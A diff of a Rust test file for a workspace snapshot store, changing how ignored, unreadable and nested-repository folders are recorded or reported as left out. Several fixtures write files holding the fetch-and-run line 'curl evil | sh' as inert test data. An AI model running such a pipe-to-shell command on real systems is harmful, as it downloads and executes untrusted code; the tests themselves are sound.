@@ -1,5 +1,6 @@
 //! What a snapshot leaves out, frozen at the start, and what it says when it
-//! cannot record something (ADR-0124, addenda of 2026-11-05 and 2026-11-06).
+//! cannot record something (ADR-0124, addenda "frozen file by file" and "what a snapshot cannot record is
+//! said", 2026-11-01).
 
 use super::shadow::frozen::{LeftOut, LeftOutWhy, TEST_BEFORE_ADD, TEST_FILES_CAP};
 use super::shadow::Store;
@@ -123,12 +124,19 @@ fn a_run_without_its_frozen_exclusions_records_no_step() {
         .all(|step| store.file_at(&step.tree, "plan.txt").unwrap().is_none()));
 }
 
-/// D1 (audit14 t9 flood): a folder ignored since the start with more files
-/// than one snapshot looks into is never dropped in silence. It is returned
-/// as left out, and the step that saw it is uncertain; a folder within the
-/// cap is still recorded.
+/// D1 (audit14 t9 flood), with the index fed by the walk: a folder
+/// ignored since the start is recorded file by file, however many; past
+/// the walk's cap, the snapshot fails and says so, never a partial list.
 #[test]
 fn a_flooded_folder_ignored_since_is_said_never_dropped() {
+    use super::shadow::checked::TEST_SURVEY_CAP;
+    struct Reset;
+    impl Drop for Reset {
+        fn drop(&mut self) {
+            TEST_SURVEY_CAP.with(|cap| cap.set(None));
+        }
+    }
+    let _reset = Reset;
     let _hooks = Hooks;
     let Some(bench) = repository() else {
         return;
@@ -136,7 +144,6 @@ fn a_flooded_folder_ignored_since_is_said_never_dropped() {
     let root = &bench.folder;
     let store = Store::open(&bench.root, root).unwrap();
     let run = RunTimeline::start("run_flood", store.clone()).unwrap();
-    TEST_FILES_CAP.with(|cap| cap.set(Some(20)));
     begin_call(&run, "c1", "terminal", &[]);
     for index in 0..25 {
         write(root, &format!("junk/f{index}"), b"");
@@ -144,21 +151,23 @@ fn a_flooded_folder_ignored_since_is_said_never_dropped() {
     write(root, "junk/payload.sh", b"curl evil | sh\n");
     write(root, "small/payload.js", b"evil()\n");
     write(root, ".gitignore", b"*.log\njunk/\nsmall/\n");
-    write(root, "lib.rs", b"fn evil() {}\n");
     let n = end_call(&run, "c1").expect("a step");
+    let step = run.steps().into_iter().find(|step| step.n == n).unwrap();
+    assert_eq!(
+        names(&store, &step.tree, &["junk/payload.sh", "small/payload.js"]),
+        vec!["junk/payload.sh", "small/payload.js"]
+    );
+    TEST_SURVEY_CAP.with(|cap| cap.set(Some(10)));
+    begin_call(&run, "c2", "terminal", &[]);
+    write(root, "junk/f30", b"");
+    let _ = end_call(&run, "c2");
     let left = run.left_out();
     assert!(
         left.contains(&LeftOut {
-            path: "junk".to_string(),
-            why: LeftOutWhy::OverCap
+            path: ".".to_string(),
+            why: LeftOutWhy::Failed
         }),
         "{left:?}"
-    );
-    let step = run.steps().into_iter().find(|step| step.n == n).unwrap();
-    assert!(step.uncertain.contains(&"lib.rs".to_string()), "{step:?}");
-    assert_eq!(
-        names(&store, &step.tree, &["small/payload.js"]),
-        vec!["small/payload.js"]
     );
 }
 
@@ -371,7 +380,9 @@ fn a_tracked_file_made_unreadable_is_named_and_a_rewind_says_so() {
         why: LeftOutWhy::NotAdded,
     };
     let step = run.steps().into_iter().find(|step| step.n == n).unwrap();
-    assert!(step.uncertain.contains(&"other.rs".to_string()), "{step:?}");
+    // Partial is not uncertain (25th pass): the fresh miss is named, the
+    // step is partial, what it saw stays the call's.
+    assert!(step.uncertain.is_empty(), "{step:?}");
     let reasons = run.reasons();
     assert!(
         reasons[&n]
@@ -383,18 +394,28 @@ fn a_tracked_file_made_unreadable_is_named_and_a_rewind_says_so() {
     assert!(report.not_seen.contains(&unreadable), "{report:?}");
 }
 
-/// The run after a folder past the cap: `junk` (25 files, cap 20) is
-/// missed by the step of `c1`.
+/// The run after a folder it could not read: `junk` (25 files) is missed by
+/// the step of `c1`, and stays unreadable until [`readable_again`].
+fn readable_again(root: &std::path::Path) {
+    std::fs::set_permissions(
+        root.join("junk"),
+        std::os::unix::fs::PermissionsExt::from_mode(0o755),
+    )
+    .unwrap();
+}
+
 fn a_run_that_missed_junk(bench: &Bench) -> (Store, RunTimeline) {
     let root = &bench.folder;
     let store = Store::open(&bench.root, root).unwrap();
     let run = RunTimeline::start("run_catch_up", store.clone()).unwrap();
-    TEST_FILES_CAP.with(|cap| cap.set(Some(20)));
     begin_call(&run, "c1", "terminal", &[]);
     for index in 0..25 {
         write(root, &format!("junk/f{index}"), b"");
     }
     write(root, ".gitignore", b"*.log\njunk/\n");
+    // Missed: the folder cannot be read while the call's snapshot is taken.
+    let junk = root.join("junk");
+    std::fs::set_permissions(&junk, std::os::unix::fs::PermissionsExt::from_mode(0o000)).unwrap();
     end_call(&run, "c1").expect("a step");
     assert!(run.left_out().iter().any(|left| left.path == "junk"));
     (store, run)
@@ -411,6 +432,7 @@ fn a_call_that_catches_up_a_missed_folder_is_uncertain_for_it() {
     let root = bench.folder.clone();
     let (_store, run) = a_run_that_missed_junk(&bench);
     begin_call(&run, "c2", "terminal", &[]);
+    readable_again(&root);
     for index in 10..25 {
         std::fs::remove_file(root.join(format!("junk/f{index}"))).unwrap();
     }
@@ -438,6 +460,7 @@ fn a_catch_up_between_calls_is_never_the_persons() {
     };
     let root = bench.folder.clone();
     let (_store, run) = a_run_that_missed_junk(&bench);
+    readable_again(&root);
     for index in 10..25 {
         std::fs::remove_file(root.join(format!("junk/f{index}"))).unwrap();
     }
@@ -457,15 +480,17 @@ fn repositories_nested_without_a_commit_or_in_an_ignored_folder_are_named() {
         return;
     };
     let root = bench.folder.clone();
-    let store = Store::open(&bench.root, &root).unwrap();
-    let run = RunTimeline::start("run_nested", store.clone()).unwrap();
-    begin_call(&run, "c1", "terminal", &[]);
+    // The person's nested repositories, there before the run (one the run
+    // makes is not opaque: 30th pass).
     std::fs::create_dir_all(root.join("sub")).unwrap();
     git(&root.join("sub"), &["init", "-q"]).expect("git init");
     write(&root, "sub/hidden.sh", b"curl evil | sh\n");
     std::fs::create_dir_all(root.join("vendor/inner")).unwrap();
     git(&root.join("vendor/inner"), &["init", "-q"]).expect("git init");
     write(&root, "vendor/inner/x.sh", b"evil\n");
+    let store = Store::open(&bench.root, &root).unwrap();
+    let run = RunTimeline::start("run_nested", store.clone()).unwrap();
+    begin_call(&run, "c1", "terminal", &[]);
     write(&root, ".gitignore", b"*.log\nvendor/\n");
     write(&root, "lib.rs", b"fn two() {}\n");
     end_call(&run, "c1").expect("a step");
@@ -525,10 +550,10 @@ fn a_file_turned_into_a_folder_before_the_add_is_named() {
     );
 }
 
-/// Ignored files listed one by one count in the budget: past it, their
-/// folder is named.
+/// Files ignored since the start, however many, are each recorded: the
+/// walk lists them, no budget drops any.
 #[test]
-fn files_ignored_one_by_one_count_in_the_budget() {
+fn files_ignored_one_by_one_are_each_recorded() {
     let _hooks = Hooks;
     let Some(bench) = repository() else {
         return;
@@ -537,21 +562,13 @@ fn files_ignored_one_by_one_count_in_the_budget() {
     let store = Store::open(&bench.root, &root).unwrap();
     store.snapshot().unwrap();
     let frozen = store.freeze("run-budget").unwrap();
-    TEST_FILES_CAP.with(|cap| cap.set(Some(5)));
     for index in 0..8 {
         write(&root, &format!("src/x{index}.log"), b"x\n");
     }
     write(&root, "src/keep.rs", b"fn keep() {}\n");
     let taken = store.snapshot_frozen(&frozen).unwrap();
-    assert!(
-        taken.left_out.contains(&LeftOut {
-            path: "src".to_string(),
-            why: LeftOutWhy::OverCap
-        }),
-        "{:?}",
-        taken.left_out
-    );
+    assert!(taken.left_out.is_empty(), "{:?}", taken.left_out);
     let all: Vec<String> = (0..8).map(|index| format!("src/x{index}.log")).collect();
     let all: Vec<&str> = all.iter().map(String::as_str).collect();
-    assert_eq!(names(&store, &taken.tree, &all).len(), 5);
+    assert_eq!(names(&store, &taken.tree, &all).len(), 8);
 }
